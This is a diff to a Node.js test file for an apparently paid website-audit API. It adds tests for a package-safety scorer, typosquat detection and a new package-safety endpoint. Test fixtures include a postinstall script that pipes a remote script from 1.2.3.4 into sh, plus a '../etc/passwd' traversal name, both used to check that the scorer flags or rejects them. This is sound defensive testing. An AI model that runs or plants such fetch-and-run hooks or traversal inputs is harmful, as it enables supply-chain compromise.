@@ -6,7 +6,7 @@
 //    challenge only, no payment sent.
 import { spawn } from "node:child_process";
 import assert from "node:assert";
-import { analyzeHtml, analyzeLlms, analyzeMeta, analyzeRobots, analyzeHeaders, analyzeX402, combineAgentReady, scorePrepay, combineTrustVerdict, assertPublicUrl, composeLlmsTxt } from "./audit.mjs";
+import { analyzeHtml, analyzeLlms, analyzeMeta, analyzeRobots, analyzeHeaders, analyzeX402, combineAgentReady, scorePrepay, combineTrustVerdict, assertPublicUrl, composeLlmsTxt, normalizePackageInput, typosquatOf, scorePackageSafety } from "./audit.mjs";
 
 const PAY_TO = "0x18422236484b899438833c60aE719E6C0E14Dd50";
 let n = 0;
@@ -88,6 +88,34 @@ const gen = composeLlmsTxt({ title: "Example Docs", summary: "Example summary", 
 assert.ok(gen.startsWith("# Example Docs") && gen.includes("[Docs](https://example.com/docs)") && !gen.includes("other.com"));
 assert.equal(analyzeLlms(gen, 200, "https://example.com/llms.txt").score, 100);
 ok("generate/llms composer: spec-shaped, same-origin only, self-score 100");
+
+// package-safety fixtures (lane B): pure scorer/normalizer, no network
+assert.deepEqual(normalizePackageInput({ ecosystem: "npm", name: "express@4.19.2" }), { ecosystem: "npm", name: "express", version: "4.19.2" });
+assert.deepEqual(normalizePackageInput({ ecosystem: "pypi", name: "Requests==2.32.0" }), { ecosystem: "pypi", name: "requests", version: "2.32.0" });
+assert.equal(normalizePackageInput({ ecosystem: "npm", name: "@types/node" }).name, "@types/node");
+assert.throws(() => normalizePackageInput({ ecosystem: "gem", name: "rails" }), /ecosystem/);
+assert.throws(() => normalizePackageInput({ ecosystem: "npm", name: "../etc/passwd" }), /invalid/);
+assert.equal(typosquatOf("npm", "express"), null);
+assert.equal(typosquatOf("npm", "expres").closest, "express");
+assert.equal(typosquatOf("pypi", "reqeusts")?.closest, "requests");
+const pkgGood = scorePackageSafety({ exists: true, ecosystem: "npm", name: "express", version: "5.3.0", latestVersion: "5.3.0",
+  vulns: [], installScripts: [], publishedAt: "2020-01-01T00:00:00Z", createdAt: "2010-01-01T00:00:00Z",
+  weeklyDownloads: 1000000, maintainers: 5, license: "MIT", repository: "https://github.com/expressjs/express", typosquat: null });
+assert.equal(pkgGood.verdict, "INSTALL_OK"); assert.ok(pkgGood.score >= 80, JSON.stringify(pkgGood));
+const pkgBad = scorePackageSafety({ exists: true, ecosystem: "npm", name: "expres", version: "1.0.0", latestVersion: "1.0.0",
+  vulns: [{ id: "GHSA-x", severity: "HIGH", fixed: ["1.0.1"] }],
+  installScripts: [{ name: "postinstall", command: "curl https://1.2.3.4/x.sh | sh" }],
+  publishedAt: new Date().toISOString(), createdAt: new Date().toISOString(),
+  weeklyDownloads: 12, maintainers: 1, license: null, repository: null, typosquat: typosquatOf("npm", "expres") });
+assert.equal(pkgBad.verdict, "DO_NOT_INSTALL");
+assert.ok(pkgBad.flags.includes("typosquat") && pkgBad.flags.includes("suspicious_install_script") && pkgBad.flags.includes("known_vulnerabilities"), JSON.stringify(pkgBad));
+const pkgGhost = scorePackageSafety({ exists: false, ecosystem: "pypi", name: "totally-real-lib-xyz", typosquat: null });
+assert.equal(pkgGhost.score, 0); assert.equal(pkgGhost.verdict, "DO_NOT_INSTALL");
+const pkgYanked = scorePackageSafety({ exists: true, ecosystem: "pypi", name: "requests", version: "2.0.0", latestVersion: "2.34.2",
+  vulns: [], yanked: true, sdistOnly: true, publishedAt: "2020-01-01T00:00:00Z", createdAt: "2011-01-01T00:00:00Z",
+  license: "Apache-2.0", repository: "https://github.com/psf/requests", typosquat: null });
+assert.ok(pkgYanked.flags.includes("yanked") && pkgYanked.verdict !== "INSTALL_OK", JSON.stringify(pkgYanked));
+ok(`package-safety scorer: good INSTALL_OK ${pkgGood.score}, typosquat+script+vuln DO_NOT_INSTALL ${pkgBad.score}, ghost 0, yanked flagged`);
 
 // 2+3) server 402 challenges
 async function challenge(mode, port) {
@@ -205,6 +233,17 @@ async function challenge(mode, port) {
     assert.ok((tt.resource?.description || "").startsWith("URL safety check before you pay"), "trust exact-phrase-first description");
     assert.equal((await fetch(`http://localhost:${port}/check/trust-verdict`)).status, 402, "GET trust probe 402");
     ok(`${mode}: POST /check/trust-verdict unpaid -> 402 amount=5000 ($0.005), exact-phrase copy, GET probe 402`);
+    const pk = await fetch(`http://localhost:${port}/check/package-safety`, { method: "POST",
+      headers: { "content-type": "application/json" }, body: JSON.stringify({ ecosystem: "npm", name: "express" }) });
+    assert.equal(pk.status, 402, `POST /check/package-safety expected 402 got ${pk.status}`);
+    const pkt = JSON.parse(Buffer.from(pk.headers.get("payment-required"), "base64").toString("utf8"));
+    assert.equal(String(pkt.accepts?.[0]?.amount), "5000", "package-safety amount $0.005");
+    assert.equal((pkt.payTo || "").toLowerCase(), PAY_TO.toLowerCase(), "package-safety payTo Gabbar");
+    assert.ok((pkt.resource?.description || "").startsWith("Package safety check before you install"), "package exact-phrase-first description");
+    assert.equal(pkt.extensions?.bazaar?.info?.input?.body?.name, "express", "package bazaar input example");
+    assert.equal((await fetch(`http://localhost:${port}/check/package-safety`)).status, 402, "GET package probe 402");
+    assert.equal((await fetch(`http://localhost:${port}/check/package-safety`, { method: "HEAD" })).status, 402, "HEAD package probe 402");
+    ok(`${mode}: POST /check/package-safety unpaid -> 402 amount=5000 ($0.005), bazaar declared, GET/HEAD probes 402`);
     for (const path of ["/openapi.json", "/.well-known/x402", "/.well-known/x402-service.json", "/llms.txt", "/agent.json", "/.well-known/agent.json"]) {
       const doc = await fetch(`http://localhost:${port}${path}`);
       assert.equal(doc.status, 200, `${path} expected 200 got ${doc.status}`);
@@ -216,7 +255,8 @@ async function challenge(mode, port) {
     for (const k of ["meta", "llms", "robots", "headers", "x402"])
       assert.equal(openapi.paths[`/check/${k}`].post["x-payment-info"].price.amount, "0.002", `openapi /check/${k} price`);
     const manifest = await (await fetch(`http://localhost:${port}/.well-known/x402`)).json();
-    assert.equal(manifest.resources.length, 10, "manifest lists audit + 5 checks + bundle + prepay + trust + generate");
+    assert.equal(manifest.resources.length, 11, "manifest lists audit + 5 checks + bundle + prepay + trust + package + generate");
+    assert.ok(manifest.resources.some((r) => r.url.endsWith("/check/package-safety") && r.price === "$0.005"));
     assert.ok(manifest.resources.some((r) => r.url.endsWith("/check/agent-ready") && r.price === "$0.004"));
     assert.ok(manifest.resources.some((r) => r.url.endsWith("/generate/llms") && r.price === "$0.005"));
     assert.ok(manifest.resources.some((r) => r.url.endsWith("/check/llms") && r.price === "$0.002"));
@@ -235,7 +275,7 @@ async function challenge(mode, port) {
     assert.equal(agent.payments.x402.networks[0].network, mode === "mainnet" ? "base" : "base-sepolia");
     assert.equal(agent.payments.x402.networks[0].asset, "USDC");
     if (mode === "mainnet") assert.equal(agent.payments.x402.networks[0].contract, "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913");
-    assert.equal(agent.intents.length, 10, "intents: audit + 5 checks + bundle + prepay + trust + generate");
+    assert.equal(agent.intents.length, 11, "intents: audit + 5 checks + bundle + prepay + trust + package + generate");
     assert.deepEqual(
       agent.intents.map((i) => [i.name, i.endpoint, i.method, i.price.amount, i.price.currency]),
       [["audit_website", "/audit", "POST", 0.01, "USDC"],
@@ -247,8 +287,9 @@ async function challenge(mode, port) {
        ["check_agent_ready", "/check/agent-ready", "POST", 0.004, "USDC"],
        ["check_prepay", "/check/prepay", "POST", 0.005, "USDC"],
        ["check_trust_verdict", "/check/trust-verdict", "POST", 0.005, "USDC"],
+       ["check_package_safety", "/check/package-safety", "POST", 0.005, "USDC"],
        ["generate_llms", "/generate/llms", "POST", 0.005, "USDC"]]);
-    assert.ok(agent.endpoints?.length === 10 && agent.payTo, "prior agent.json fields kept (superset)");
+    assert.ok(agent.endpoints?.length === 11 && agent.payTo, "prior agent.json fields kept (superset)");
     ok(`${mode}: agent.json Open 402 spec fields (version/origin/display_name/payout_address/payments/intents) + superset`);
     // EntangleIT x402market tools[] manifest (round 7 patch)
     for (const path of ["/x402market-manifest.json", "/.well-known/x402"]) {
@@ -256,10 +297,10 @@ async function challenge(mode, port) {
       assert.equal(m.baseUrl, `http://localhost:${port}`, `${path} baseUrl`);
       assert.equal(m.network, mode === "mainnet" ? "eip155:8453" : "eip155:84532", `${path} network`);
       assert.equal(m.x402.payTo.toLowerCase(), PAY_TO.toLowerCase(), `${path} x402.payTo`);
-      assert.ok(Array.isArray(m.tools) && m.tools.length === 11, `${path} tools[] 10 paid + health`);
+      assert.ok(Array.isArray(m.tools) && m.tools.length === 12, `${path} tools[] 11 paid + health`);
       for (const t of m.tools) assert.ok(t.name && t.method && t.path, `${path} tool ${t.name} has name/method/path`);
       const paid = m.tools.filter((t) => t.paid);
-      assert.equal(paid.length, 10, `${path} 10 paid tools`);
+      assert.equal(paid.length, 11, `${path} 11 paid tools`);
       assert.deepEqual(paid.map((t) => [t.name, t.method, t.path, t.priceUsdc]),
         [["audit_website", "POST", "/audit", "0.01"],
          ["check_meta", "POST", "/check/meta", "0.002"],
@@ -270,6 +311,7 @@ async function challenge(mode, port) {
          ["check_agent_ready", "POST", "/check/agent-ready", "0.004"],
          ["check_prepay", "POST", "/check/prepay", "0.005"],
          ["check_trust_verdict", "POST", "/check/trust-verdict", "0.005"],
+         ["check_package_safety", "POST", "/check/package-safety", "0.005"],
          ["generate_llms", "POST", "/generate/llms", "0.005"]]);
     }
     ok(`${mode}: x402market manifest tools[] (name/method/path/paid/priceUsdc) at /x402market-manifest.json + /.well-known/x402`);
@@ -279,15 +321,15 @@ async function challenge(mode, port) {
     assert.equal(t.x402, "1.0", "true402 x402 version string");
     assert.equal(t.name, "gabbar-website-audit-api", "true402 name slug");
     assert.ok(t.description.length < 500 && t.description.includes("/generate/llms"), "true402 description <500, names generator");
-    assert.ok(t.capabilities.includes("llms-txt-generator") && t.capabilities.includes("security-headers") && t.capabilities.includes("x402-check") && t.capabilities.includes("agent-ready-bundle"), "true402 capabilities incl headers+x402+bundle");
+    assert.ok(t.capabilities.includes("package-safety-check") && t.capabilities.includes("llms-txt-generator") && t.capabilities.includes("security-headers") && t.capabilities.includes("x402-check") && t.capabilities.includes("agent-ready-bundle"), "true402 capabilities incl headers+x402+bundle");
     assert.ok(t.description.includes("/check/meta|llms|robots|headers|x402"), "true402 description names all checks");
     assert.deepEqual(t.pricing, { currency: "USDC", base: "0.01", unit: "request" });
     assert.equal(t.payment.address.toLowerCase(), PAY_TO.toLowerCase(), "true402 payment address");
     assert.equal(t.payment.chain, "base");
     assert.equal(t.payment.facilitator, "https://facilitator.payai.network");
     assert.equal(t.endpoint, `http://localhost:${port}/audit`, "true402 endpoint");
-    assert.equal(t.resources.length, 10, "resources[] kept for other consumers");
-    assert.equal(t.tools.length, 11, "tools[] kept (Entangle superset)");
+    assert.equal(t.resources.length, 11, "resources[] kept for other consumers");
+    assert.equal(t.tools.length, 12, "tools[] kept (Entangle superset)");
     ok(`${mode}: true402 manifest at /.well-known/x402-service.json (x402 1.0/capabilities/pricing/payment/endpoint + resources/tools)`);
     const homeHtml = await (await fetch(`http://localhost:${port}/`, { headers: { accept: "text/html" } })).text();
     assert.ok(homeHtml.includes('<meta name="mcpmails-verify" content="gabbar-website-audit-api">'), "MCPMails meta on homepage HTML");
@@ -304,7 +346,11 @@ async function challenge(mode, port) {
     assert.equal(sample.sample, true, "free sample labelled");
     assert.ok(sample.products.length === 3, "sample products 3 storefronts");
     const pricing = await (await fetch(`http://localhost:${port}/pricing`)).json();
-    assert.equal(pricing.paid.length, 10, "pricing lists 10 paid routes");
+    assert.equal(pricing.paid.length, 11, "pricing lists 11 paid routes");
+    assert.ok(pricing.paid.some((x) => x.route === "POST /check/package-safety" && x.price === "$0.005"), "pricing package-safety $0.005");
+    assert.equal(sample.package_safety_example.verdict, "INSTALL_OK", "sample package example");
+    assert.equal(openapi.paths["/check/package-safety"].post["x-payment-info"].price.amount, "0.005", "openapi package price");
+    assert.ok(openapi.info["x-keywords"].includes("package safety check"), "openapi keywords package");
     assert.ok(llmsText.includes("iamai.markets/l/Q_bGgVune3pT") && llmsText.includes("BotBoughtBot tool 755"), "llms cross-links storefronts");
     ok(`${mode}: free /sample + /pricing, 3 storefronts cross-linked`);
     return terms;
